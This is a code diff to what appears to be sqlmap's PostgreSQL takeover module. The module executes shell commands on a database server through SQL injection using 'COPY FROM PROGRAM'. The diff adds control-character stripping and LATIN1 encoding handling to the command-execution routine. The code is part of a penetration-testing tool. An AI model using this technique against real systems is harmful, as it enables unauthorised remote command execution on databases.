@@ -19,6 +19,7 @@ from lib.core.common import randomStr
 from lib.core.common import unArrayizeValue
 from lib.core.compat import LooseVersion
 from lib.core.convert import getText
+from lib.core.convert import getUnicode
 from lib.core.data import conf
 from lib.core.data import kb
 from lib.core.data import logger
@@ -105,13 +106,16 @@ class Takeover(GenericTakeover):
 
         if isStackingAvailable() or conf.direct or inject.getGadget():
             if not Backend.isOs(OS.WINDOWS):
-                cmd = "(%s\n)||true" % cmd  # NOTE: whole output is being dropped in case of a non-zero exit status
+                cmd = "(%s\n)|tr -d '\\000-\\003\\015'" % cmd  # NOTE: whole output is being dropped in case of a non-zero exit status, NUL, (stray) CR or characters used below
+
+            # NOTE: otherwise whole output is being dropped in case of an invalid UTF-8 (e.g. binary) content
+            latin = inject.checkBooleanExpression("CURRENT_SETTING('server_encoding')='UTF8'")
 
             # Reference: https://medium.com/greenwolf-security/authenticated-arbitrary-command-execution-on-postgresql-9-3-latest-cd18945914d5
             self._forgedCmd = "DROP TABLE IF EXISTS %s;" % self.cmdTblName
             self._forgedCmd += "CREATE TABLE %s(%s text);" % (self.cmdTblName, self.tblField)
             # NOTE: default (text) format fails on tabs and interprets backslashes inside of the command output
-            self._forgedCmd += "COPY %s FROM PROGRAM E'%s' WITH (FORMAT csv, DELIMITER E'\\x01', QUOTE E'\\x02', NULL E'\\x03');" % (self.cmdTblName, cmd.replace("\\", "\\134").replace("'", "''"))  # NOTE: otherwise e.g. \x00 would be decoded inside of HTTP request
+            self._forgedCmd += "COPY %s FROM PROGRAM E'%s' WITH (FORMAT csv, DELIMITER E'\\x01', QUOTE E'\\x02', NULL E'\\x03'%s);" % (self.cmdTblName, cmd.replace("\\", "\\134").replace("'", "''"), ", ENCODING 'LATIN1'" if latin else "")  # NOTE: otherwise e.g. \x00 would be decoded inside of HTTP request
             inject.goStacked(self._forgedCmd)
 
             # NOTE: aggregated as blind techniques can't retrieve multiple rows
@@ -120,6 +124,11 @@ class Takeover(GenericTakeover):
 
             if not (output or "").strip():
                 output = None
+            elif latin:
+                try:
+                    output = getUnicode(output).encode("latin1").decode("utf8")
+                except UnicodeError:
+                    pass
 
             self._cleanupCmd = "DROP TABLE %s" % self.cmdTblName
             inject.goStacked(self._cleanupCmd)
